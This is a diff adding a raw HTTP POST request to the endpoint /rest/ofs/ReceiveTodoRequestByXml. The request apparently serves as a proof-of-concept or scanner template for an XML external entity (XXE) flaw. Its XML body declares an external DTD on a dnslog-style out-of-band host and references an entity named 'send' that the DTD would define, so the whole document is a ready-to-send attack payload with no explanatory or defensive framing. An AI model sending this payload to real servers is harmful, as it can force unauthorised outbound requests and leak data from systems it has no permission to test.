@@ -1,0 +1,7 @@
+POST /rest/ofs/ReceiveTodoRequestByXml HTTP/1.1
+Host: 
+Content-Type: application/xml
+
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE syscode SYSTEM "http://ReceiveTodoRequestByXml.xxxx.dnslog.pw/xxe">
+<M><syscode>&send;</syscode></M>
